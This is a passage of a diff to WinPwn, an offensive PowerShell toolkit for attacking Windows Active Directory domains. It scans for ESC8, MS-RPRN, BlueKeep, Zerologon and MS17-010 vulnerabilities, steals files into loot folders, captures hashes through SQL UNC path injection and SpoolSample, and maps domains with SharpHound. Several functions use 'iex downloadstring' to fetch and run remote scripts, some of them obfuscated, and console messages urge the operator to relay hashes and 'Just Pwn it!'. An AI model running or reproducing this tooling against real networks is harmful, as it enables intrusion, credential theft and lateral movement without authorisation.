+            $client = New-Object System.Net.Sockets.TcpClient
+            $beginConnect = $client.BeginConnect($FQDN,"80",$null,$null)
+            Sleep 2
+            if($client.Connected)
+            {
+                Write-Host -ForegroundColor Yellow "$FQDN has Port 80 opened, maybe vulnerable!"
+                if(!$consoleoutput){$FQDN >> "$currentPath\DomainRecon\ADCS_Maybe_ESC8_Vulnerable.txt"}
+                try
+                {
+                    $CertURI = "http://" + $FQDN + "/certsrv/certfnsh.asp" 
+                    $WebResponse = iwr  -UseDefaultCredentials -MaximumRedirection 1 -uri $CertURI
+                    if ($WebResponse.Content -Match "Active Directory Certificate Services")
+                    {
+                        Write-Host -ForegroundColor Red "$FQDN serves certificates over HTTP or has only redirects to HTTPS and is therefore ESC8 vulnerable!"
+                        if(!$consoleoutput){$FQDN >> "$currentPath\Vulnerabilities\ADCS_ESC8_Vulnerable.txt"}
+                    }
+                    else
+                    {
+                        Write-Host -ForegroundColor Yellow "$FQDN hosts a Webserver over HTTP but doesn't match the ADCS content, check that manually!"
+                    }
+                }
+                catch
+                {
+                    Write-Host -ForegroundColor Yellow "Not able to connect to $CertURI, maybe the current user is not authorized"
+                }
+                $client.Close()
+
+            }
+            else
+            {
+                Write-Host -ForegroundColor Yellow "$FQDN has Port 80 closed, still checking 443 as the server can be vulnerable if channel binding is disabled!"
+                $client = New-Object System.Net.Sockets.TcpClient
+                $beginConnect = $client.BeginConnect($FQDN,"443",$null,$null)
+                Sleep 2
+                if($client.Connected)
+                {
+                    Write-Host -ForegroundColor Yellow "$FQDN has Port 443 opened, maybe vulnerable!"
+                    if(!$consoleoutput){$FQDN >> "$currentPath\DomainRecon\ADCS_Maybe_ESC8_HTTPS_Vulnerable.txt"}
+                    try
+                    {
+                        $CertURI = "https://" + $FQDN + "/certsrv/certfnsh.asp" 
+                        $WebResponse = iwr  -UseDefaultCredentials -MaximumRedirection 0 -uri $CertURI
+                        if ($WebResponse.Content -Match "Active Directory Certificate Services")
+                        {
+                            Write-Host -ForegroundColor Red "$FQDN serves certificates over HTTPS and is therefore potentially ESC8 vulnerable!"
+                            if(!$consoleoutput){$FQDN >> "$currentPath\Vulnerabilities\ADCS_ESC8_HTTPS_Vulnerable.txt"}
+                        }
+                        else
+                        {
+                            Write-Host -ForegroundColor Yellow "$FQDN hosts a Webserver over HTTPS but doesn't match the ADCS content, check that manually!"
+                        }
+                    }
+                    catch
+                    {
+                        Write-Host -ForegroundColor Yellow "Not able to connect to $CertURI, maybe the current user is not authorized"
+                    }
+                    $client.Close()
+
+               }
+            }
+            
+            
+        }
+        catch
+        {
+            Write-Host -ForegroundColor Yellow "$FQDN cannot be resolved"
+        }
+    }
 }
 
 function Domainshares
@@ -2096,7 +3050,7 @@ __        ___       ____
         Write-Host "================ WinPwn ================"
         Write-Host -ForegroundColor Green '1. Passhunt search for Powerview found shares!'
         Write-Host -ForegroundColor Green '2. Run Snaffler! '
-        Write-Host -ForegroundColor Green '3. Exit. '
+        Write-Host -ForegroundColor Green '3. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
 
@@ -2106,7 +3060,7 @@ __        ___       ____
              2{Snaffler}
        }
     }
- While ($masterquestion -ne 3)
+  While ($masterquestion -ne 3)
 
 }
 
@@ -2125,24 +3079,24 @@ function Snaffler
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     
-    iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Snaffler.ps1')
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Snaffler.ps1')
     if (!$noninteractive)
     {
         Write-Host -ForegroundColor Yellow "Get a copy of all found files to the loot folder?"
         $answer = Read-Host
-	    if ($othersystems -eq "yes" -or $othersystems -eq "y" -or $othersystems -eq "Yes" -or $othersystems -eq "Y")
-	    {
-		    mkdir $currentPath\LootFiles
-        	    if(!$consoleoutput){Invoke-Snaffler -command "-u -s -m $currentPath\LootFiles\ -o $currentPath\DomainRecon\Snaffler.txt"}else{Invoke-Snaffler -command "-u -s -m $currentPath\LootFiles\"}
-	    }
-	    else
-	    {
-		    if(!$consoleoutput){Invoke-Snaffler -command "-u -s -o $currentPath\DomainRecon\Snaffler.txt"}else{Invoke-Snaffler -command "-u -s "}
-	    }
+      if ($othersystems -eq "yes" -or $othersystems -eq "y" -or $othersystems -eq "Yes" -or $othersystems -eq "Y")
+      {
+        mkdir $currentPath\LootFiles
+              if(!$consoleoutput){Invoke-Snaffler -command "-u -s -m $currentPath\LootFiles\ -o $currentPath\DomainRecon\Snaffler.txt"}else{Invoke-Snaffler -command "-u -s -m $currentPath\LootFiles\"}
+      }
+      else
+      {
+        if(!$consoleoutput){Invoke-Snaffler -command "-u -s -o $currentPath\DomainRecon\Snaffler.txt"}else{Invoke-Snaffler -command "-u -s "}
+      }
     }
     else
     {
-    	Invoke-Snaffler -command "-u"
+      Invoke-Snaffler -command "-u"
     }
 }
 
@@ -2157,7 +3111,7 @@ function oxidresolver
         [Switch]
         $consoleoutput
     )
-    iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-OxidResolver.ps1')
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-OxidResolver.ps1')
     if(!$consoleoutput){pathcheck}
     if(!$consoleoutput){Invoke-Oxidresolver >> "$currentPath\DomainRecon\OxidBindings.txt"}
     else{Invoke-Oxidresolver}
@@ -2186,45 +3140,45 @@ function Spoolvulnscan
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if (!$exploit)
     {   
-        IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')         
-	    Write-Host -ForegroundColor Yellow 'Checking Domain Controllers for MS-RPRN RPC-Service! If its available, you can nearly do DCSync.' #https://www.slideshare.net/harmj0y/derbycon-the-unintended-risks-of-trusting-active-directory
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/SpoolerScanner/master/SpoolerScan.ps1')
+        IEX ($viewdevobfs)         
+      Write-Host -ForegroundColor Yellow 'Checking Domain Controllers for MS-RPRN RPC-Service!' #https://www.slideshare.net/harmj0y/derbycon-the-unintended-risks-of-trusting-active-directory
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/SpoolerScanner/master/SpoolerScan.ps1')
         $domcontrols = spinster
         
         
         foreach ($domc in $domcontrols.IPAddress)
         {
             if(!$consoleoutput){$domc > "$currentPath\DomainRecon\DC-IPs.txt"}
-		   	try{
+        try{
                    if (spoolscan -target $domc)
                    {
-                            Write-Host -ForegroundColor Yellow 'Found vulnerable DC. You can take the DC-Hash for SMB-Relay attacks now'
+                            Write-Host -ForegroundColor Yellow 'Found vulnerable DC. You can take the DC-Hash for SMB-Relay attacks now / or maybe NTLMv1 downgrade (https://gist.github.com/S3cur3Th1sSh1t/0c017018c2000b1d5eddf2d6a194b7bb)'
                             if(!$consoleoutput){echo "$domc" >> "$currentPath\Vulnerabilities\MS-RPNVulnerableDC.txt"}else{Write-Host -ForegroundColor Red "$domc is vulnerable"}
                    }
-			   }
+         }
                catch
                {
                     Write-Host "Got an error"
                }
         }
         $othersystems = "no"
-		if (!$noninteractive)
+    if (!$noninteractive)
         {
             $othersystems = Read-Host -Prompt 'Start MS-RPRN RPC Service Scan for other active Windows Servers in the domain? (yes/no)'
         }
         if ($othersystems -eq "yes" -or $othersystems -eq "y" -or $othersystems -eq "Yes" -or $othersystems -eq "Y")
         {
-		    	Write-Host -ForegroundColor Yellow 'Searching for active Servers in the domain, this can take a while depending on the domain size'
-		    	$ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
-		    	foreach ($acserver in $ActiveServers.dnshostname)
+          Write-Host -ForegroundColor Yellow 'Searching for active Servers in the domain, this can take a while depending on the domain size'
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
+          foreach ($acserver in $ActiveServers.dnshostname)
                 {
-				    try{
-                        	if (spoolscan -target $acserver)
-                        	{
-                            		Write-Host -ForegroundColor Yellow "Found vulnerable Server - $acserver. You can take the DC-Hash for SMB-Relay attacks now"
-                            		if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\MS-RPNVulnerableServers.txt"}else{Write-Host "$acserver is vulnerable";$servers += $acserver}
-                        	}
-				        }catch{Write-Host "Got an error"}
+            try{
+                          if (spoolscan -target $acserver)
+                          {
+                                Write-Host -ForegroundColor Yellow "Found vulnerable Server - $acserver. You can take the Computer-Account Hash for SMB-Relay attacks / or maybe NTLMv1 downgrade (https://gist.github.com/S3cur3Th1sSh1t/0c017018c2000b1d5eddf2d6a194b7bb)"
+                                if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\MS-RPNVulnerableServers.txt"}else{Write-Host "$acserver is vulnerable";$servers += $acserver}
+                          }
+                }catch{Write-Host "Got an error"}
                 }
         }
         if (!$noninteractive)
@@ -2238,16 +3192,17 @@ function Spoolvulnscan
     if ($exploit){$answer = "yes"}
     if ($answer -eq "yes" -or $answer -eq "y" -or $answer -eq "Yes" -or $answer -eq "Y")
     {
-              if ((!$captureIP) -and (!$noninteractive))
+              if (($captureIP -eq "") -and ($noninteractive))
               {
                 Write-Host -ForegroundColor Yellow "You have to specify an hash capturing IP-Adress via -captureIP parameter!"
+      return
               }
-              elseif((!$captureIP))
+              elseif($captureIP -eq "")
               {
                  Write-Host -ForegroundColor Yellow "Please enter the hash capturing IP-Adress:"
                  $captureIP = Read-Host
               }
-              IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Spoolsample.ps1')
+              IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Spoolsample.ps1')
               if(!$consoleoutput)
               {
                 if (test-path "$currentPath\Vulnerabilities\MS-RPNVulnerableDC.txt")
@@ -2293,7 +3248,7 @@ function GPORemoteAccessPolicy
     )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpGPO-RemoteAccessPolicies.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpGPO-RemoteAccessPolicies.ps1')
     if(!$consoleoutput){Invoke-SharpGPO-RemoteAccessPolicies >> $currentPath\DomainRecon\GPO-RemoteAccess.txt}else{Invoke-SharpGPO-RemoteAccessPolicies}
     if (($noninteractive) -and (!$consoleoutput))
     {
@@ -2312,7 +3267,7 @@ function RBCD-Check
     )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Get-RBCD-Threaded.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Get-RBCD-Threaded.ps1')
     $Domain = [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain().Name
     if(!$consoleoutput){Invoke-Get-RBCD-Threaded -Command "-s -d $Domain" >> $currentPath\DomainRecon\ResourceBasedConstrainedDelegation-Check.txt}else{Invoke-Get-RBCD-Threaded -Command "-s -d $Domain"}
     if (($noninteractive) -and (!$consoleoutput))
@@ -2334,7 +3289,7 @@ function Printercheck
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpPrinter.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpPrinter.ps1')
     if(!$consoleoutput){Invoke-SharpPrinter >> $currentPath\DomainRecon\printercheck.txt}else{Invoke-SharpPrinter}
     if($noninteractive -and (!$consoleoutput)){
         Get-Content $currentPath\DomainRecon\printercheck.txt
@@ -2343,7 +3298,7 @@ function Printercheck
 }
 function GPOAudit
 {
-<#
+  <#
         .DESCRIPTION
         Check Group Policies for common misconfigurations using Grouper2 from l0ss.
         Author: @S3cur3Th1sSh1t
@@ -2361,8 +3316,32 @@ function GPOAudit
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     # todo interactive + consoleoutput
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Grouper2.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Grouper2.ps1')
     Invoke-Grouper2 -command "-i 4 -f $currentPath\DomainRecon\GPOAudit.html"
+}
+
+function Grouper3
+{
+  <#
+        .DESCRIPTION
+        Check Group Policies for common misconfigurations using Grouper3 from l0ss.
+        Author: @S3cur3Th1sSh1t
+        License: BSD 3-Clause
+    #>
+    #Domain Recon
+        [CmdletBinding()]
+    Param (
+        [Switch]
+        $noninteractive,
+        [Switch]
+        $consoleoutput   
+    )
+
+    if(!$consoleoutput){pathcheck}
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+    # todo interactive + consoleoutput
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Grouper3.ps1')
+    Invoke-Grouper3 -command "-a 2 -f $currentPath\DomainRecon\Grouper3.log"
 }
 
 
@@ -2379,16 +3358,13 @@ function reconAD
     # sense-of-security - ADRecon
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    # todo interactive
-    Write-Host -ForegroundColor Yellow 'Downloading ADRecon Script:'
-    Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/ADRecon.ps1' -Outfile "$currentPath\DomainRecon\ADrecon\recon.ps1"
     Write-Host -ForegroundColor Yellow 'Executing ADRecon Script:'
-    cmd /c start powershell -Command {"$currentPath\DomainRecon\ADrecon\recon.ps1"}
+    IEX (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/ADRecon.ps1')
 }
 
 function Bluekeep
 {
-<#
+  <#
         .DESCRIPTION
         Search AD for pingable Windows servers and Check if they are vulnerable to bluekeep. Original script by https://github.com/vletoux @Pingcastle
         Author: @S3cur3Th1sSh1t
@@ -2406,13 +3382,13 @@ function Bluekeep
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    IEX (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/bluekeepscan.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
+    IEX (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/bluekeepscan.ps1')
+    IEX ($viewdevobfs)
     $serversystems = "yes"
     if (!$noninteractive){$serversystems = Read-Host -Prompt 'Start Bluekeep Scan for Windows Servers only (alternatively we can scan all Windows 7 Clients)? (yes/no)'}
     if ($serversystems -eq "yes" -or $serversystems -eq "y" -or $serversystems -eq "Yes" -or $serversystems -eq "Y")
     {
-	    if(Test-Path -Path "$currentPath\DomainRecon\Windows_Servers.txt")
+      if(Test-Path -Path "$currentPath\DomainRecon\Windows_Servers.txt")
         {
               Write-Host -ForegroundColor Yellow "Found an existing Server list, using this one instead of generating a new one!"
              $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Servers.txt"
@@ -2420,24 +3396,24 @@ function Bluekeep
         else
         {
             Write-Host -ForegroundColor Yellow 'Searching for active Servers in the domain, this can take a while depending on the domain size'
-	        $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
             $ActiveServers = $ActiveServers.dnshostname
             if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Servers.txt"}
         }
-	    foreach ($acserver in $ActiveServers)
+      foreach ($acserver in $ActiveServers)
         {
-		try{
-         	if (bluekeepscan -target $acserver)
+      try{
+          if (bluekeepscan -target $acserver)
                 {
-                	Write-Host -ForegroundColor Yellow 'Found vulnerable Server, putting it to .\VUlnerabilities\bluekeep_VulnerableServers.txt!'
+                  Write-Host -ForegroundColor Yellow 'Found vulnerable Server, putting it to .\VUlnerabilities\bluekeep_VulnerableServers.txt!'
                     if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\bluekeep_VulnerableServers.txt"}else{Write-Host -ForegroundColor red "$acserver is vulnerable"}
                 }
-		}catch{Write-Host "Got an error"}
+      }catch{Write-Host "Got an error"}
         }
     }
     else
     {
-       	if(Test-Path -Path "$currentPath\DomainRecon\Windows_Systems.txt")
+        if(Test-Path -Path "$currentPath\DomainRecon\Windows_Systems.txt")
         {
             Write-Host -ForegroundColor Yellow "Found an existing Windows system list, using this one instead of generating a new one!"
             $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Systems.txt"
@@ -2445,19 +3421,19 @@ function Bluekeep
         else
         {
             Write-Host -ForegroundColor Yellow 'Searching every windows system in the domain, this can take a while depending on the domain size'
-	        $ActiveServers = breviaries -Ping -OperatingSystem "Windows*"
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows*"
             $ActiveServers = $ActiveServers.dnshostname
             if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Systems.txt"}
         }
-	    foreach ($acserver in $ActiveServers)
+      foreach ($acserver in $ActiveServers)
             {
-		    try{
-         	    if (bluekeepscan -target $acserver)
+        try{
+              if (bluekeepscan -target $acserver)
                     {
-                	    Write-Host -ForegroundColor Yellow "Found vulnerable System - $acserver. Just Pwn it!"
+                      Write-Host -ForegroundColor Yellow "Found vulnerable System - $acserver. Just Pwn it!"
                         if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\bluekeep_VulnerableSystems.txt"}else{Write-Host -ForegroundColor Red "$acserver is vulnerable"}
                     }
-		    }catch{Write-Host "Got an error"}
+        }catch{Write-Host "Got an error"}
         }
     }
 
@@ -2465,7 +3441,7 @@ function Bluekeep
 
 function zerologon
 {
-<#
+  <#
         .DESCRIPTION
         Search in AD for Zerologon vulnerable DCs
         Author: @S3cur3Th1sSh1t
@@ -2481,16 +3457,16 @@ function zerologon
     )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')         
-	Write-Host -ForegroundColor Yellow 'Searching for zerologon vulnerable Domain Controllers - if vulnerable you can pwn everything in 5 minutes.' 
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-Zerologon.ps1')
+    IEX ($viewdevobfs)         
+  Write-Host -ForegroundColor Yellow 'Searching for zerologon vulnerable Domain Controllers - if vulnerable you can pwn everything in 5 minutes.' 
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-Zerologon.ps1')
     $domcontrols = spinster
         
         
     foreach ($domc in $domcontrols.name)
     {
         if(!$consoleoutput){$domc > "$currentPath\DomainRecon\DC-FQDN.txt"}
-	 	try{
+    try{
 
 
                 $Results = Invoke-Zerologon -fqdn $domc
@@ -2502,7 +3478,7 @@ function zerologon
                     if(!$consoleoutput){$domc >> "$currentPath\Vulnerabilities\ZerologonvulnerableDC.txt"}
 
                 }
-	       }
+         }
            catch
            {
                 Write-Host "Got an error"
@@ -2513,7 +3489,7 @@ function zerologon
 
 function MS17-10
 {
-<#
+  <#
         .DESCRIPTION
         Search in AD for pingable Windows servers and Check if they are vulnerable to MS17-10. Original script by https://github.com/vletoux @PingCastle
         Author: @S3cur3Th1sSh1t
@@ -2530,8 +3506,8 @@ function MS17-10
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    IEX (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/ms17-10.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
+    IEX (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/ms17-10.ps1')
+    IEX ($viewdevobfs)
     $serversystems = "yes"
     if(!$noninteractive)
     {
@@ -2539,7 +3515,7 @@ function MS17-10
     }
     if ($serversystems -eq "yes" -or $serversystems -eq "y" -or $serversystems -eq "Yes" -or $serversystems -eq "Y")
     {
-	    if(Test-Path -Path "$currentPath\DomainRecon\Windows_Servers.txt")
+      if(Test-Path -Path "$currentPath\DomainRecon\Windows_Servers.txt")
         {
             Write-Host -ForegroundColor Yellow "Found an existing Server list, using this one instead of generating a new one!"
             $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Servers.txt"
@@ -2547,24 +3523,24 @@ function MS17-10
         else
         {
             Write-Host -ForegroundColor Yellow 'Searching for active Servers in the domain, this can take a while depending on the domain size'
-	        $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
             $ActiveServers = $ActiveServers.dnshostname
             if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Servers.txt"}
         }
-	foreach ($acserver in $ActiveServers)
+    foreach ($acserver in $ActiveServers)
         {
-		try{
-         	if (Scan-MS17-10 -target $acserver)
+      try{
+          if (Scan-MS17-10 -target $acserver)
                 {
-                	Write-Host -ForegroundColor Yellow "Found vulnerable Server - $acserver. Just Pwn this system!"
+                  Write-Host -ForegroundColor Yellow "Found vulnerable Server - $acserver. Just Pwn this system!"
                     if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\MS17-10_VulnerableServers.txt"}else{Write-Host -ForegroundColor Red "$acserver is vulnerable to MS17-10!"}
                 }
-		}catch{Write-Host "Got an error"}
+      }catch{Write-Host "Got an error"}
         }
     }
     else
     {
-       	if(Test-Path -Path "$currentPath\DomainRecon\Windows_Systems.txt")
+        if(Test-Path -Path "$currentPath\DomainRecon\Windows_Systems.txt")
         {
             Write-Host -ForegroundColor Yellow "Found an existing Windows system list, using this one instead of generating a new one!"
             $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Systems.txt"
@@ -2572,19 +3548,19 @@ function MS17-10
         else
         {
             Write-Host -ForegroundColor Yellow 'Searching every windows system in the domain, this can take a while depending on the domain size'
-	        $ActiveServers = breviaries -Ping -OperatingSystem "Windows*"
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows*"
             $ActiveServers = $ActiveServers.dnshostname
             if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Systems.txt"}
         }
-	foreach ($acserver in $ActiveServers)
+    foreach ($acserver in $ActiveServers)
         {
-		try{
-         	if (Scan-MS17-10 -target $acserver)
+      try{
+          if (Scan-MS17-10 -target $acserver)
                 {
-                	Write-Host -ForegroundColor Yellow 'Found vulnerable System - $acserver. Just Pwn it!'
+                  Write-Host -ForegroundColor Yellow 'Found vulnerable System - $acserver. Just Pwn it!'
                     if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\MS17-10_VulnerableSystems.txt"}else{Write-Host -ForegroundColor Red "$acserver is vulnerable to MS17-10!"}
                 }
-		}catch{Write-Host "Got an error"}
+      }catch{Write-Host "Got an error"}
         }
     }
 
@@ -2592,7 +3568,7 @@ function MS17-10
 
 function PowerSQL
 {
-<#
+  <#
         .DESCRIPTION
         AD-Search for SQL-Servers. Login for current user tests. Default Credential Testing, UNC-PATH Injection SMB Hash extraction. Original Scipt from https://github.com/NetSPI/
         Author: @S3cur3Th1sSh1t
@@ -2610,7 +3586,7 @@ function PowerSQL
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
     Write-Host -ForegroundColor Yellow 'Searching for SQL Server instances in the domain:'
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/PowerUpSQL.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/PowerUpSQL.ps1')
     if(!$consoleoutput){Get-SQLInstanceDomain -Verbose >> "$currentPath\DomainRecon\SQLServers.txt"}
     
     Write-Host -ForegroundColor Yellow 'Checking login with the current user Account:'
@@ -2626,10 +3602,9 @@ function PowerSQL
     {
         if(!$consoleoutput){
             Get-SQLServerInfo -Verbose -Instance $line >> "$currentPath\DomainRecon\SQLServer_Accessible_GeneralInformation.txt"
-            Invoke-SQLDumpInfo -Verbose -Instance $line $line >> "$currentPath\DomainRecon\SQLServer_Accessible_DumpInformation.txt"
-	        $SQLComputerName = $Targets.Computername
-            Invoke-SQLAudit -Verbose -Instance $line >> "$currentPath\Vulnerabilities\SQLServer_Accessible_Audit_$SQLComputerName.txt"
-	        Get-SQLServerLinkCrawl -verbose -instance "$line" >> "$currentPath\Vulnerabilities\SQLServerLinks_Pot_LateralMovement.txt"
+            Invoke-SQLDumpInfo -Verbose -Instance $line >> "$currentPath\DomainRecon\SQLServer_Accessible_DumpInformation.txt"
+            Invoke-SQLAudit -Verbose -Instance $line >> "$currentPath\Vulnerabilities\SQLServer_Accessible_Audit_AllServers.txt"
+          Get-SQLServerLinkCrawl -verbose -instance "$line" >> "$currentPath\Vulnerabilities\SQLServerLinks_Pot_LateralMovement.txt"
             mkdir "$currentPath\DomainRecon\SQLInfoDumps"
             $Targets | Get-SQLColumnSampleDataThreaded -Verbose -Threads 10 -Keyword "password,pass,credit,ssn,pwd" -SampleSize 2 -ValidateCC -NoDefaults >> "$currentPath\DomainRecon\SQLServer_Accessible_PotentialSensitiveData.txt" 
         }
@@ -2638,11 +3613,11 @@ function PowerSQL
             Write-Host -ForegroundColor Yellow '-------> SQL Login Info'
             Get-SQLServerInfo -Verbose -Instance $line
             Invoke-SQLDumpInfo -Verbose -Instance $line
-	        $SQLComputerName = $Targets.Computername
+          $SQLComputerName = $Targets.Computername
             Write-Host -ForegroundColor Yellow '-------> SQL Audit'
             Invoke-SQLAudit -Verbose -Instance $line 
             Write-Host -ForegroundColor Yellow '-------> Potential Lateral Movement over LinkCrawl'
-	        Get-SQLServerLinkCrawl -verbose -instance "$line"
+          Get-SQLServerLinkCrawl -verbose -instance "$line"
         }
     }
     if(!$consoleoutput){
@@ -2656,13 +3631,13 @@ function PowerSQL
             if ($responder -eq "yes" -or $responder -eq "y" -or $responder -eq "Yes" -or $responder -eq "Y")
             {
                 $smbip = Read-Host -Prompt 'Please enter the IP-Address of the hash capturing Network Interface:'
-	            Invoke-SQLUncPathInjection -Verbose -CaptureIp $smbip
+              Invoke-SQLUncPathInjection -Verbose -CaptureIp $smbip
             }
             else
             {
                 $smbip = Get-currentIP
                 Inveigh
-	            Invoke-SQLUncPathInjection -Verbose -CaptureIp $smbip.IPv4Address.IPAddress
+              Invoke-SQLUncPathInjection -Verbose -CaptureIp $smbip.IPv4Address.IPAddress
             }    
         }
     }
@@ -2673,7 +3648,7 @@ function PowerSQL
 
 function Get-currentIP
 {
-<#
+  <#
         .DESCRIPTION
         Gets the current active IP-Address configuration.
         Author: @S3cur3Th1sSh1t
@@ -2684,12 +3659,47 @@ function Get-currentIP
     return $IPaddress
 }
 
+function SharpHoundMenu
+{
+  @'
+
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+
+   --> SharpHoundMenu
+
+'@
+    do
+    {
+        Write-Host "================ WinPwn ================"
+        Write-Host -ForegroundColor Green '1. Run SharpHound for the current domain!'
+        Write-Host -ForegroundColor Green '2. Run SharpHound for another domain! '
+        Write-Host -ForegroundColor Green '3. Run SharpHound for all trusted domains! '
+        Write-Host -ForegroundColor Green '4. Go back '
+        Write-Host "================ WinPwn ================"
+        $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+
+        Switch ($masterquestion) 
+        {
+             1{Sharphound -noninteractive}
+             2{SharpHound}
+             3{SharpHound -alltrustedomains}
+       }
+    }
+  While ($masterquestion -ne 4)
+
+}
+
 function Sharphound
 {
-<#
+  <#
         .DESCRIPTION
         Downloads Sharphound.exe and collects All AD-Information for Bloodhound https://github.com/BloodHoundAD
-        Author: @S3cur3Th1sSh1t
+        Author: @S3cur3Th1sSh1t, @Luemmelsec
         License: BSD 3-Clause
     #>
     #Domain Recon / Lateral Movement Phase
